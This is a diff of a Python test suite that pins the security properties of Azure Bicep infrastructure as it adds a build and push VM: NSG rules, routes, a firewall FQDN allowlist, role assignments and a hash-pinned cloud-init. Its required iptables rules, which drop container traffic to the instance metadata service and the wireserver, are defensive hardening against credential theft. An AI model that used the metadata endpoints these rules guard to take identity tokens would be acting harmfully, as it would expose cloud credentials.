@@ -28,6 +28,32 @@ with its storage account, two more capped workspaces (the egress evidence and th
 console logs; all three workspaces carry a daily-cap alert), and the probe
 job (the only job definition, digest-pinned, no identity).
 
+WI#27 adds the push host and pins it here: a VM in its own subnet (snet-build, its own NSG with
+no inbound rule and its own route table to the firewall), no public IP, no password login,
+Trusted Launch and encryption at host, an OS image pinned by version, and the push identity
+(id-lf-push) attached to it alone; AcrPush on exactly the two registries for that identity
+alone; the firewall's build-host collection (MCR and the package indexes, from snet-build
+only); the private-endpoint NSG admitting snet-build to both registries' endpoints. And the
+image-allowlist contract (R-IMAGE-ALLOWLIST, #28): every container image reference in the
+deployed tree is a registry@sha256 digest listed in catalogue/images.json. WI#27 fix round 1
+adds: the push host's first-boot cloud-init (customData, its exact bytes pinned: the container
+engine with BuildKit's network-host entitlement off and DOCKER-USER drops for the metadata
+service and the wireserver), snet-build without default outbound access, the build NSG narrowed
+from Internet to the build sources' tags and range, pypi.org out of the build egress, ACA
+container templates as literal JSON with image-shaped strings scanned under any key, and a
+source scan of every infra/**/*.bicep for image literals (an unreferenced module included).
+WI#27 fix round 2 adds: in ACA resources no expression-valued key, registry hosts matched
+case-insensitively (also in the source scan), fail-closed on any string-building expression
+(concat(), format(), ...), and variables() and passed parameters followed; the cloud-init installs
+the buildx plugin, writes daemon.json only after the packages, updates the packages before Docker
+starts, runs fail-fast in a pinned order, and refuses a missing DOCKER-USER chain.
+WI#27 fix round 3 (operator decision 2026-10-21) replaces the ACA image scan with an allowlist by
+construction: in every Microsoft.App resource, ASCII keys unique after case-folding, every ARM
+expression at a pinned (type, path) (ACA_EXPRESSION_ALLOWLIST) and followed fail-closed, and every
+`image` value a listed literal digest; the what-if image loop reads keys the same way and admits no
+expression in a Microsoft.App payload. The SSH key credential exemption is pinned to its two
+templates (main and the push host module).
+
 Plain tests compile every template with Bicep (the standalone ``bicep`` CLI if it
 is present, otherwise ``az bicep``) and check the compiled ARM JSON. Every security
 property is asserted on the WHOLE compiled tree that main.bicep deploys (main plus
@@ -48,8 +74,10 @@ default and fail, rather than skip, when there is none.
 from __future__ import annotations
 
 import ast
+import base64
 import copy
 import functools
+import hashlib
 import ipaddress
 import json
 import os
@@ -63,6 +91,8 @@ from pathlib import Path
 
 import pytest
 
+from poc.sandbox import images as image_allowlist
+
 ROOT = Path(__file__).resolve().parent.parent
 INFRA = ROOT / "infra"
 CONSTANTS = INFRA / "constants.bicep"
@@ -75,9 +105,15 @@ SUBSCRIPTION = os.environ.get("LF_POC_SUBSCRIPTION", "development-platfrom-st")
 # set, the azure-marked what-if passes it like infra/deploy.sh does.
 GATEWAY_STATIC_IP = os.environ.get("LF_POC_GATEWAY_STATIC_IP", "")
 
-# Built-in role: AcrPull. The only role the templates may assign.
+# Built-in roles: AcrPull for the two pull identities on the gateway registry, and (WI#27)
+# AcrPush for the push identity on each of the two registries. The only roles the templates
+# may assign.
 ACR_PULL_ROLE_ID = "7f951dda-4ed3-4680-a7ca-43fe172d538d"
+ACR_PUSH_ROLE_ID = "8311e382-0749-4cb8-b61a-304f252e45ec"
 PULL_IDENTITY_NAMES = {"id-lf-sandbox-pull", "id-lf-gateway"}
+# The push host's identity (WI#27): AcrPush on both registries, attached to the push host VM only.
+PUSH_IDENTITY_NAME = "id-lf-push"
+IDENTITY_NAMES = PULL_IDENTITY_NAMES | {PUSH_IDENTITY_NAME}
 
 # Every resource declaration in the compiled tree (main + nested modules), by type:
 # type -> number of declarations. A type that is not listed (public IP, NAT
@@ -87,22 +123,23 @@ PULL_IDENTITY_NAMES = {"id-lf-sandbox-pull", "id-lf-gateway"}
 # private endpoint or DNS zone, ...). `existing` references are pinned separately.
 EXPECTED_TREE_DECLARATIONS = {
     "Microsoft.Resources/resourceGroups": 1,
-    "Microsoft.Resources/deployments": 14,
+    "Microsoft.Resources/deployments": 15,
     # The gateway environment's workspace and (WI#16) two more capped ones, the bypass evidence
     # (firewall and DNS logs) and the sandbox environment's console/system logs, each with its
     # daily-cap alert (one logAnalytics.bicep per workspace).
     "Microsoft.OperationalInsights/workspaces": 3,
     "Microsoft.Insights/scheduledQueryRules": 3,
-    # One per non-firewall subnet (WI#24): gateway, sandbox, private endpoints.
-    "Microsoft.Network/networkSecurityGroups": 3,
+    # One per non-firewall subnet (WI#24): gateway, sandbox, private endpoints; and (WI#27) build.
+    "Microsoft.Network/networkSecurityGroups": 4,
     "Microsoft.Network/virtualNetworks": 1,
-    # WI#16: one route table per ACA subnet.
-    "Microsoft.Network/routeTables": 2,
-    # WI#16: Azure Firewall Basic, its policy and two rule collection groups, and its two public
-    # IPs (data plane and management), the only public IPs in the tree.
+    # WI#16: one route table per ACA subnet; WI#27: one for snet-build.
+    "Microsoft.Network/routeTables": 3,
+    # WI#16: Azure Firewall Basic, its policy and two rule collection groups (WI#27: three, with
+    # the push host's), and its two public IPs (data plane and management), the only public IPs
+    # in the tree.
     "Microsoft.Network/azureFirewalls": 1,
     "Microsoft.Network/firewallPolicies": 1,
-    "Microsoft.Network/firewallPolicies/ruleCollectionGroups": 2,
+    "Microsoft.Network/firewallPolicies/ruleCollectionGroups": 3,
     "Microsoft.Network/publicIPAddresses": 2,
     # WI#16: the VNet's DNS resolver policy with its three domain lists and rules and one VNet link.
     "Microsoft.Network/dnsResolverPolicies": 1,
@@ -114,10 +151,15 @@ EXPECTED_TREE_DECLARATIONS = {
     "Microsoft.Storage/storageAccounts": 1,
     # WI#16: the probe job, the only job definition.
     "Microsoft.App/jobs": 1,
-    "Microsoft.ManagedIdentity/userAssignedIdentities": 2,
+    # The two pull identities and (WI#27) the push identity.
+    "Microsoft.ManagedIdentity/userAssignedIdentities": 3,
     # The gateway registry (WI#17) and the anonymous-pull sandbox registry (WI#24).
     "Microsoft.ContainerRegistry/registries": 2,
-    "Microsoft.Authorization/roleAssignments": 1,  # one copy loop over the two pull identities
+    # One AcrPull copy loop over the two pull identities, and (WI#27) one AcrPush per registry.
+    "Microsoft.Authorization/roleAssignments": 3,
+    # WI#27: the push host VM and its one NIC (no public IP).
+    "Microsoft.Compute/virtualMachines": 1,
+    "Microsoft.Network/networkInterfaces": 1,
     # The gateway environment and the sandbox environment (WI#24), each with its diagnostic
     # setting; WI#16 adds the firewall's and the DNS policy's.
     "Microsoft.App/managedEnvironments": 2,
@@ -132,8 +174,9 @@ EXPECTED_TREE_DECLARATIONS = {
     "Microsoft.Network/privateDnsZones/A": 1,
 }
 # `existing` references: the AcrPull identity lookup, the subscription's Network Watcher (the flow
-# log's parent) and the DNS policy the gateway DNS module adds its rule to (WI#16).
-EXPECTED_TREE_EXISTING = {"Microsoft.ManagedIdentity/userAssignedIdentities": 1, "Microsoft.Network/networkWatchers": 1,
+# log's parent) and the DNS policy the gateway DNS module adds its rule to (WI#16); the push
+# identity's lookups for its AcrPush assignments and for the push host VM (WI#27).
+EXPECTED_TREE_EXISTING = {"Microsoft.ManagedIdentity/userAssignedIdentities": 3, "Microsoft.Network/networkWatchers": 1,
                           "Microsoft.Network/dnsResolverPolicies": 1}
 # apiVersion of every declaration (and `existing` reference) in the tree. A different version
 # is a different resource schema (new properties, changed defaults), so it is reviewed, not
@@ -173,26 +216,38 @@ EXPECTED_API_VERSIONS = {
     "Microsoft.Network/networkWatchers/flowLogs": "2024-05-01",
     "Microsoft.Storage/storageAccounts": "2024-01-01",
     "Microsoft.App/jobs": "2024-03-01",
+    # WI#27. Virtual machines: 2024-07-01 carries securityProfile (Trusted Launch, encryption at
+    # host) and storageProfile.diskControllerType; a live what-if accepted it (2026-10-17).
+    "Microsoft.Compute/virtualMachines": "2024-07-01",
+    "Microsoft.Network/networkInterfaces": "2024-05-01",
 }
 # Top-level keys a resource may carry. Anything else (condition, identity, kind, zones,
 # extendedLocation, plan, managedBy, subscriptionId, ...) fails: a `condition` could switch
 # off the NSG or the diagnostic setting without removing it from the template.
 RESOURCE_KEYS = {"type", "apiVersion", "name", "location", "tags", "sku", "properties", "dependsOn",
                  "copy", "existing", "scope", "resourceGroup"}
-# The one type-scoped exception: a storage account must carry `kind` (pinned to StorageV2 by
-# _check_flow_logs). No other resource may.
-TYPE_RESOURCE_KEYS = {"Microsoft.Storage/storageAccounts": {"kind"}}
+# The type-scoped exceptions: a storage account must carry `kind` (pinned to StorageV2 by
+# _check_flow_logs), and (WI#27) the push host VM carries `identity` (exactly the push identity,
+# pinned by _check_identities and _check_push_host). No other resource may.
+TYPE_RESOURCE_KEYS = {"Microsoft.Storage/storageAccounts": {"kind"}, "Microsoft.Compute/virtualMachines": {"identity"}}
 # Main's deploy-time parameters and their defaults. The NSG rules are written against the
 # subnet prefixes, the endpoint IPs derived from privateEndpointSubnetPrefix and the gateway
 # destination derived from gatewayStaticIp, so their values are part of the contract (the
 # live what-if resolves them). gatewayStaticIp is empty until the operator's second pass.
+# WI#27: snet-build's prefix, and the push host's SSH public key, which has NO default (None):
+# the operator passes it at deploy time, so no key material is in the tree.
 EXPECTED_MAIN_PARAMS = {"vnetAddressPrefix": "10.40.0.0/16", "infraSubnetPrefix": "10.40.0.0/24",
                         "privateEndpointSubnetPrefix": "10.40.1.0/27", "sandboxSubnetPrefix": "10.40.2.0/26",
                         "firewallSubnetPrefix": "10.40.3.0/26", "firewallManagementSubnetPrefix": "10.40.3.64/26",
-                        "gatewayStaticIp": ""}
+                        "buildSubnetPrefix": "10.40.4.0/28", "pushHostSshPublicKey": None, "gatewayStaticIp": ""}
 # The prefix parameters main passes to the network module unchanged.
 NETWORK_PREFIX_PARAMS = ("vnetAddressPrefix", "infraSubnetPrefix", "privateEndpointSubnetPrefix", "sandboxSubnetPrefix",
-                         "firewallSubnetPrefix", "firewallManagementSubnetPrefix")
+                         "firewallSubnetPrefix", "firewallManagementSubnetPrefix", "buildSubnetPrefix")
+# A syntactically valid OpenSSH ed25519 public key whose 32 key bytes are all zero (a low-order
+# curve point, which no Ed25519 key generation yields): no private key exists for it, so it is no
+# key material. The offline deploy.sh tests and the read-only
+# what-if pass it for pushHostSshPublicKey (nothing is deployed with it).
+PLACEHOLDER_SSH_PUBLIC_KEY = "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA"
 # Main's outputs: what a deployment hands back to the operator (ids, names, client ids, the
 # gateway environment's static IP for the second pass; no secret). A new output is a new
 # disclosure surface, so the set is pinned.
@@ -205,6 +260,8 @@ EXPECTED_MAIN_OUTPUTS = {
     # WI#16: the separate workspace, the firewall's actual private IP (the routes' next hop, read
     # back through the firewall module's guard) and the probe job's name.
     "egressLogAnalyticsWorkspaceId", "firewallPrivateIp", "probeJobName",
+    # WI#27: the push host VM's name (the run-command target).
+    "pushHostName",
 }
 # The Bicep CLI these pins were taken with. EXPECTED_API_VERSIONS["Microsoft.Resources/deployments"]
 # (the version Bicep emits for modules) and MUTATION_WARNINGS (linter codes) depend on it.
@@ -224,10 +281,10 @@ EXPECTED_WHAT_IF_RESOURCES = {
     "Microsoft.Resources/resourceGroups": 1,
     "Microsoft.OperationalInsights/workspaces": 3,
     "Microsoft.Insights/scheduledQueryRules": 3,
-    "Microsoft.Network/routeTables": 2,
+    "Microsoft.Network/routeTables": 3,
     "Microsoft.Network/azureFirewalls": 1,
     "Microsoft.Network/firewallPolicies": 1,
-    "Microsoft.Network/firewallPolicies/ruleCollectionGroups": 2,
+    "Microsoft.Network/firewallPolicies/ruleCollectionGroups": 3,
     "Microsoft.Network/publicIPAddresses": 2,
     "Microsoft.Network/dnsResolverPolicies": 1,
     "Microsoft.Network/dnsResolverDomainLists": 3,
@@ -236,11 +293,14 @@ EXPECTED_WHAT_IF_RESOURCES = {
     "Microsoft.Network/networkWatchers/flowLogs": 1,
     "Microsoft.Storage/storageAccounts": 1,
     "Microsoft.App/jobs": 1,
-    "Microsoft.Network/networkSecurityGroups": 3,
+    "Microsoft.Network/networkSecurityGroups": 4,
     "Microsoft.Network/virtualNetworks": 1,
-    "Microsoft.ManagedIdentity/userAssignedIdentities": 2,
+    "Microsoft.ManagedIdentity/userAssignedIdentities": 3,
     "Microsoft.ContainerRegistry/registries": 2,
-    "Microsoft.Authorization/roleAssignments": 2,
+    # Two AcrPull (the copy loop) and two AcrPush (WI#27).
+    "Microsoft.Authorization/roleAssignments": 4,
+    "Microsoft.Compute/virtualMachines": 1,
+    "Microsoft.Network/networkInterfaces": 1,
     "Microsoft.App/managedEnvironments": 2,
     "Microsoft.Insights/diagnosticSettings": 4,
     "Microsoft.Network/privateEndpoints": 2,
@@ -262,13 +322,15 @@ GATEWAY_DNS_MODULE_TYPES = sorted([*GATEWAY_DNS_TYPES.values(), "Microsoft.Netwo
 GATEWAY_NSG = "nsg-lf-aca-infra"
 SANDBOX_NSG = "nsg-lf-aca-sandbox"
 PE_NSG = "nsg-lf-private-endpoints"
+BUILD_NSG = "nsg-lf-build"
 # The complete rule set of each NSG, per direction:
 #   name -> (access, priority, protocol, source, source port, destination, destination port).
 # Placeholders: "<infra>" the gateway subnet prefix, "<sandbox>" the sandbox subnet prefix,
 # "<gateway>" the gateway destination (main's gatewayDestinationPrefix: the gateway
 # environment's static IP /32 once set, the gateway subnet until then), "<registry-ip>" /
 # "<data-ip>" the gateway registry endpoint's two static IPs and "<sandbox-registry-ip>" /
-# "<sandbox-data-ip>" the sandbox registry endpoint's (EXPECTED_ENDPOINT_IP_VARS). Any rule
+# "<sandbox-data-ip>" the sandbox registry endpoint's (EXPECTED_ENDPOINT_IP_VARS), "<build>" the
+# push host subnet prefix (WI#27). Any rule
 # that is added, removed, widened, narrowed, reordered or renamed fails the tests. Image
 # pulls reach each registry only through its private endpoint, on 443, to exactly its two
 # addresses, each from its own ACA subnet only, never the whole private-endpoint subnet: a
@@ -335,6 +397,37 @@ EXPECTED_NSG_RULES = {
             "AllowAcrDataEndpointInbound": ("Allow", 121, "Tcp", "<infra>", "*", "<data-ip>", "443"),
             "AllowSandboxAcrRegistryEndpointInbound": ("Allow", 130, "Tcp", "<sandbox>", "*", "<sandbox-registry-ip>", "443"),
             "AllowSandboxAcrDataEndpointInbound": ("Allow", 131, "Tcp", "<sandbox>", "*", "<sandbox-data-ip>", "443"),
+            # WI#27: the push host reaches both registries' endpoints (it pushes to both).
+            "AllowBuildAcrRegistryEndpointInbound": ("Allow", 140, "Tcp", "<build>", "*", "<registry-ip>", "443"),
+            "AllowBuildAcrDataEndpointInbound": ("Allow", 141, "Tcp", "<build>", "*", "<data-ip>", "443"),
+            "AllowBuildSandboxAcrRegistryEndpointInbound": ("Allow", 142, "Tcp", "<build>", "*", "<sandbox-registry-ip>",
+                                                            "443"),
+            "AllowBuildSandboxAcrDataEndpointInbound": ("Allow", 143, "Tcp", "<build>", "*", "<sandbox-data-ip>", "443"),
+            "DenyAllInbound": ("Deny", 4096, "*", "*", "*", "*", "*"),
+        },
+    },
+    # WI#27: the push host. No inbound rule at all (run-command reaches the VM through its agent).
+    # Out: both registries' endpoints (443), documentary DNS, and HTTPS to the build sources'
+    # address ranges only (fix round 1, S-M3; no Internet rule): MCR's two tags (as on the ACA
+    # subnets), packages.microsoft.com's AzureFrontDoor.Frontend and files.pythonhosted.org's
+    # Fastly range (no tag exists; the range it resolved to and Fastly publishes, 2026-10-18).
+    # The route table hands these flows to the firewall, whose build-host collection admits only
+    # BUILD_FQDNS by SNI.
+    BUILD_NSG: {
+        "Outbound": {
+            "AllowBuildAcrRegistryEndpointOutbound": ("Allow", 150, "Tcp", "<build>", "*", "<registry-ip>", "443"),
+            "AllowBuildAcrDataEndpointOutbound": ("Allow", 151, "Tcp", "<build>", "*", "<data-ip>", "443"),
+            "AllowBuildSandboxAcrRegistryEndpointOutbound": ("Allow", 152, "Tcp", "<build>", "*", "<sandbox-registry-ip>",
+                                                             "443"),
+            "AllowBuildSandboxAcrDataEndpointOutbound": ("Allow", 153, "Tcp", "<build>", "*", "<sandbox-data-ip>", "443"),
+            "AllowBuildAzureDnsOutbound": ("Allow", 200, "*", "<build>", "*", "168.63.129.16", "53"),
+            "AllowBuildMcrOutbound": ("Allow", 300, "Tcp", "<build>", "*", "MicrosoftContainerRegistry", "443"),
+            "AllowBuildMcrFrontDoorOutbound": ("Allow", 301, "Tcp", "<build>", "*", "AzureFrontDoor.FirstParty", "443"),
+            "AllowBuildPackagesOutbound": ("Allow", 302, "Tcp", "<build>", "*", "AzureFrontDoor.Frontend", "443"),
+            "AllowBuildPythonFilesOutbound": ("Allow", 303, "Tcp", "<build>", "*", "151.101.0.0/16", "443"),
+            "DenyAllOutbound": ("Deny", 4096, "*", "*", "*", "*", "*"),
+        },
+        "Inbound": {
             "DenyAllInbound": ("Deny", 4096, "*", "*", "*", "*", "*"),
         },
     },
@@ -366,18 +459,21 @@ EXPECTED_GATEWAY_DESTINATION_VAR = (
 
 # The VNet's subnets, by the names main passes, in declaration order. Subnets are selected
 # BY NAME wherever they are used (never by position). WI#16 adds Azure Firewall's two subnets
-# (names fixed by Azure), which carry no NSG and no route table.
+# (names fixed by Azure), which carry no NSG and no route table; WI#27 the push host's.
 ACA_SUBNET_NAME = "snet-aca-infra"
 PE_SUBNET_NAME = "snet-private-endpoints"
 SANDBOX_SUBNET_NAME = "snet-aca-sandbox"
 FW_SUBNET_NAME = "AzureFirewallSubnet"
 FW_MGMT_SUBNET_NAME = "AzureFirewallManagementSubnet"
-EXPECTED_SUBNET_NAMES = [ACA_SUBNET_NAME, PE_SUBNET_NAME, SANDBOX_SUBNET_NAME, FW_SUBNET_NAME, FW_MGMT_SUBNET_NAME]
+BUILD_SUBNET_NAME = "snet-build"
+EXPECTED_SUBNET_NAMES = [ACA_SUBNET_NAME, PE_SUBNET_NAME, SANDBOX_SUBNET_NAME, FW_SUBNET_NAME, FW_MGMT_SUBNET_NAME,
+                         BUILD_SUBNET_NAME]
 # Each subnet's prefix parameter and, except the firewall's, its own NSG (never shared, never swapped).
 SUBNET_PREFIX_PARAMS = {ACA_SUBNET_NAME: "infraSubnetPrefix", PE_SUBNET_NAME: "privateEndpointSubnetPrefix",
                         SANDBOX_SUBNET_NAME: "sandboxSubnetPrefix", FW_SUBNET_NAME: "firewallSubnetPrefix",
-                        FW_MGMT_SUBNET_NAME: "firewallManagementSubnetPrefix"}
-SUBNET_NSGS = {ACA_SUBNET_NAME: GATEWAY_NSG, PE_SUBNET_NAME: PE_NSG, SANDBOX_SUBNET_NAME: SANDBOX_NSG}
+                        FW_MGMT_SUBNET_NAME: "firewallManagementSubnetPrefix", BUILD_SUBNET_NAME: "buildSubnetPrefix"}
+SUBNET_NSGS = {ACA_SUBNET_NAME: GATEWAY_NSG, PE_SUBNET_NAME: PE_NSG, SANDBOX_SUBNET_NAME: SANDBOX_NSG,
+               BUILD_SUBNET_NAME: BUILD_NSG}
 FIREWALL_SUBNETS = (FW_SUBNET_NAME, FW_MGMT_SUBNET_NAME)
 SUBNET_KEYS = {"addressPrefix", "networkSecurityGroup", "delegations", "routeTable"}
 VNET_KEYS = {"addressSpace", "subnets"}
@@ -390,7 +486,8 @@ VNET_KEYS = {"addressSpace", "subnets"}
 # endpoint. Placeholders as in EXPECTED_NSG_RULES, plus "<firewall-ip>" (main's firewallPrivateIp).
 GATEWAY_RT = "rt-lf-aca-infra"
 SANDBOX_RT = "rt-lf-aca-sandbox"
-SUBNET_ROUTE_TABLES = {ACA_SUBNET_NAME: GATEWAY_RT, SANDBOX_SUBNET_NAME: SANDBOX_RT}
+BUILD_RT = "rt-lf-build"
+SUBNET_ROUTE_TABLES = {ACA_SUBNET_NAME: GATEWAY_RT, SANDBOX_SUBNET_NAME: SANDBOX_RT, BUILD_SUBNET_NAME: BUILD_RT}
 EXPECTED_ROUTES = {
     GATEWAY_RT: {"default-to-firewall": ("0.0.0.0/0", "VirtualAppliance", "<firewall-ip>"),
                  "registry-endpoint-direct": ("<registry-ip>/32", "VnetLocal", None),
@@ -398,6 +495,12 @@ EXPECTED_ROUTES = {
     SANDBOX_RT: {"default-to-firewall": ("0.0.0.0/0", "VirtualAppliance", "<firewall-ip>"),
                  "registry-endpoint-direct": ("<sandbox-registry-ip>/32", "VnetLocal", None),
                  "registry-data-endpoint-direct": ("<sandbox-data-ip>/32", "VnetLocal", None)},
+    # WI#27: the push host keeps all four endpoints direct (it pushes to both registries).
+    BUILD_RT: {"default-to-firewall": ("0.0.0.0/0", "VirtualAppliance", "<firewall-ip>"),
+               "registry-endpoint-direct": ("<registry-ip>/32", "VnetLocal", None),
+               "registry-data-endpoint-direct": ("<data-ip>/32", "VnetLocal", None),
+               "sandbox-registry-endpoint-direct": ("<sandbox-registry-ip>/32", "VnetLocal", None),
+               "sandbox-registry-data-endpoint-direct": ("<sandbox-data-ip>/32", "VnetLocal", None)},
 }
 # The firewall's private IP: main's one derivation (cidrHost index 3 of AzureFirewallSubnet, the
 # first address Azure hands out there), passed unchanged to the routes and to the firewall module,
@@ -412,10 +515,12 @@ EXPECTED_FIREWALL_IP_GUARD = (
 
 # WI#16 firewall: Basic, one policy, application rules only. Per rule collection group:
 #   group -> (priority, {collection -> (priority, action, {rule -> (sources, protocols, target FQDNs)})}).
-# "<infra>"/"<sandbox>" are the ACA subnet prefixes. The deny-all group is the lowest priority.
+# "<infra>"/"<sandbox>" are the ACA subnet prefixes, "<build>" snet-build's (WI#27). The deny-all
+# group is the lowest priority.
 FIREWALL_NAME = "afw-lf-agent-poc"
 FIREWALL_POLICY = "afwp-lf-agent-poc"
 FIREWALL_MODULE_TYPES = sorted(["Microsoft.Network/azureFirewalls", "Microsoft.Network/firewallPolicies",
+                                "Microsoft.Network/firewallPolicies/ruleCollectionGroups",
                                 "Microsoft.Network/firewallPolicies/ruleCollectionGroups",
                                 "Microsoft.Network/firewallPolicies/ruleCollectionGroups",
                                 "Microsoft.Network/publicIPAddresses", "Microsoft.Network/publicIPAddresses",
@@ -427,11 +532,20 @@ ENTRA_LOGIN_HOST = "login.microsoftonline.com"
 PLATFORM_FQDNS = ("mcr.microsoft.com", "*.data.mcr.microsoft.com", "packages.aks.azure.com", "acs-mirror.azureedge.net")
 ENTRA_FQDNS = ("login.microsoft.com", ENTRA_LOGIN_HOST, f"*.{ENTRA_LOGIN_HOST}", "*.login.microsoft.com",
                "*.identity.azure.net")
+# WI#27: what the push host builds from, from snet-build only: MCR (base images; its layer blobs
+# come from the Microsoft-only data.mcr.microsoft.com subtree, the platform collections' reviewed
+# wildcard), Azure Linux's package repository, and the Python package index's file host (wheels
+# installed by direct URL and hash with --no-index; fix round 1, S-M3: pypi.org is out). No
+# Docker Hub, no pypi.org, no upload.pypi.org.
+BUILD_FQDNS = ("mcr.microsoft.com", "*.data.mcr.microsoft.com", "packages.microsoft.com", "files.pythonhosted.org")
 EXPECTED_FIREWALL_RULES = {
     "rcg-platform": (200, {
         "sandbox-platform": (100, "Allow", {"sandbox-aca-platform": (("<sandbox>",), (("Https", 443),), PLATFORM_FQDNS)}),
         "gateway-platform": (110, "Allow", {"gateway-aca-platform": (("<infra>",), (("Https", 443),),
                                                                      PLATFORM_FQDNS + ENTRA_FQDNS)}),
+    }),
+    "rcg-build": (300, {
+        "build-host": (100, "Allow", {"build-images-and-packages": (("<build>",), (("Https", 443),), BUILD_FQDNS)}),
     }),
     "rcg-deny-all": (65000, {
         "deny-all": (65000, "Deny", {"deny-all": (("*",), (("Http", 80), ("Https", 443)), ("*",))}),
@@ -470,7 +584,10 @@ EXPECTED_DNS_ALLOWLIST = ("mcr.microsoft.com.", "packages.aks.azure.com.", "acs-
                           f"{ENTRA_LOGIN_HOST}.", "login.microsoft.com.", "identity.azure.net.",
                           "<gateway-registry>.azurecr.io.", "<gateway-registry>.<location>.data.azurecr.io.",
                           "<sandbox-registry>.azurecr.io.", "<sandbox-registry>.<location>.data.azurecr.io.",
-                          "privatelink.azurecr.io.")
+                          "privatelink.azurecr.io.",
+                          # WI#27: the push host's build sources (mcr.microsoft.com. is listed above;
+                          # pypi.org. is not, fix round 1 S-M3).
+                          "packages.microsoft.com.", "files.pythonhosted.org.")
 DNS_BLOCK_ALL = (".",)
 
 # WI#16 flow log: on the sandbox subnet, in the subscription's existing Network Watcher (the one
@@ -505,6 +622,206 @@ EXPECTED_PROBE_JOB_PROPERTIES = {
                       "manualTriggerConfig": {"parallelism": 1, "replicaCompletionCount": 1}},
     "template": {"containers": [{"name": "probe", "image": PROBE_IMAGE, "command": ["sleep"], "args": ["120"],
                                  "resources": {"cpu": "[json('0.25')]", "memory": "0.5Gi"}}]}}
+
+# WI#27 push host: the one VM, in snet-build, with exactly these compiled properties. No public
+# IP (its one NIC has one private IP configuration), password login off (the SSH public key is a
+# deploy-time parameter without a default, Azure's required Linux credential, unusable without an
+# inbound path), Trusted Launch with Secure Boot and vTPM, encryption at host, the OS image pinned
+# by version (Azure Linux 3 Gen2, read with `az vm image show` on 2026-10-17), the push identity
+# alone attached. Size Standard_D2als_v6, not the B1s/B2s the story priced: those are restricted
+# for this subscription in the region (`az vm list-skus`: NotAvailableForSubscription, read
+# 2026-10-18), and the newer B-series families (Basv2, Bsv2) have a zero core quota on it (what-if
+# preflight QuotaExceeded, 2026-10-17).
+PUSH_HOST_VM = "vm-lf-push"
+PUSH_HOST_ADMIN = "lfpush"
+PUSH_HOST_SIZE = "Standard_D2als_v6"
+PUSH_HOST_IMAGE = {"publisher": "MicrosoftCBLMariner", "offer": "azure-linux-3", "sku": "azure-linux-3-gen2",
+                   "version": "3.20260923.01"}
+# A pinned marketplace image version is numeric dot-separated (never `latest`).
+PINNED_IMAGE_VERSION = re.compile(r"\d+(?:\.\d+)+")
+PUSH_HOST_SECURITY = {"securityType": "TrustedLaunch", "uefiSettings": {"secureBootEnabled": True, "vTpmEnabled": True},
+                      "encryptionAtHost": True}
+EXPECTED_PUSH_HOST_IDENTITY = {"type": "UserAssigned", "userAssignedIdentities": {
+    "[format('{0}', resourceId('Microsoft.ManagedIdentity/userAssignedIdentities', parameters('identityName')))]": {}}}
+PUSH_HOST_SSH_KEYS = [{"path": "[format('/home/{0}/.ssh/authorized_keys', parameters('adminUsername'))]",
+                       "keyData": "[parameters('sshPublicKey')]"}]
+# Fix round 1 (S-M1): the push host's first-boot cloud-init, passed as customData (Bicep inlines the
+# file as base64 in a template variable). Pinned by the sha256 of its exact bytes; any edit is a
+# reviewed re-pin. Checked ahead of the hash, for clear messages: the cloud-config header (without
+# it cloud-init ignores the file), the DOCKER-USER drops for the instance metadata service and the
+# wireserver (TCP 80 and 32526; DNS on 53 stays open), the docker.service drop-in that applies them
+# after every daemon start, Docker managing iptables, and BuildKit's network-host and
+# security-insecure entitlements off. Host networking for builds is forbidden outright, and no
+# credential-shaped value may appear (customData is readable by anyone who can read the VM).
+# Fix round 2: the buildx plugin is installed (without it `docker build` falls back to the legacy
+# builder, which ignores the entitlements: security N2); daemon.json is staged and written into
+# place only after the packages are installed (reviewer N3), and the runcmd steps run fail-fast
+# in this order (PUSH_HOST_CLOUD_INIT_RUNCMD_ORDER); the package update runs before Docker starts
+# and so before the runbook's gate (security N4); the rules script refuses a missing DOCKER-USER
+# chain instead of creating one nothing jumps to (reviewer N4).
+PUSH_HOST_CLOUD_INIT_SHA256 = "ed9ed9fad85c67aee8d6c6777752d027b00c269ee091d4306c16c8a3c1f60a04"
+PUSH_HOST_CLOUD_INIT_HEADER = "#cloud-config\n"
+PUSH_HOST_CLOUD_INIT_REQUIRED = (
+    "add -d 169.254.169.254/32 -j DROP",
+    "add -d 168.63.129.16/32 -p tcp --dport 80 -j DROP",
+    "add -d 168.63.129.16/32 -p tcp --dport 32526 -j DROP",
+    "ExecStartPost=/usr/local/sbin/lf-docker-user-rules",
+    '"iptables": true',
+    '"network-host": false',
+    '"security-insecure": false',
+    "iptables -S DOCKER-USER >/dev/null",
+    "moby-buildx",
+)
+PUSH_HOST_CLOUD_INIT_FORBIDDEN = ("--network host", "--network=host", '"network-host": true', "iptables -N DOCKER-USER",
+                                  "- path: /etc/docker/daemon.json")
+# The runcmd lines, which must all appear, in this order (each after the previous one).
+PUSH_HOST_CLOUD_INIT_RUNCMD_ORDER = (
+    "  - set -eu\n",
+    "  - [tdnf, -y, update]\n",
+    "  - [tdnf, -y, install, moby-engine, moby-cli, moby-buildx, jq]\n",
+    '  - [install, -D, -m, "0644", /usr/local/share/lf-push/daemon.json, /etc/docker/daemon.json]\n',
+    "  - [systemctl, daemon-reload]\n",
+    "  - [systemctl, enable, docker.service]\n",
+    "  - [systemctl, restart, docker.service]\n",
+)
+# What the exact property comparison sees in place of the customData value once it has been verified.
+PUSH_HOST_CLOUD_INIT = f"<cloud-init sha256:{PUSH_HOST_CLOUD_INIT_SHA256}>"
+EXPECTED_PUSH_HOST_VM_PROPERTIES = {
+    "hardwareProfile": {"vmSize": PUSH_HOST_SIZE},
+    "storageProfile": {"diskControllerType": "NVMe", "imageReference": PUSH_HOST_IMAGE,
+                       "osDisk": {"createOption": "FromImage", "caching": "ReadWrite", "deleteOption": "Delete",
+                                  "managedDisk": {"storageAccountType": "StandardSSD_LRS"}}},
+    "osProfile": {"computerName": "[parameters('name')]", "adminUsername": "[parameters('adminUsername')]",
+                  "linuxConfiguration": {"disablePasswordAuthentication": True, "provisionVMAgent": True,
+                                         "ssh": {"publicKeys": PUSH_HOST_SSH_KEYS}},
+                  "allowExtensionOperations": True, "customData": PUSH_HOST_CLOUD_INIT},
+    "securityProfile": PUSH_HOST_SECURITY,
+    "networkProfile": {"networkInterfaces": [
+        {"id": "[resourceId('Microsoft.Network/networkInterfaces', format('nic-{0}', parameters('name')))]",
+         "properties": {"deleteOption": "Delete"}}]},
+}
+EXPECTED_PUSH_HOST_NIC_PROPERTIES = {"ipConfigurations": [
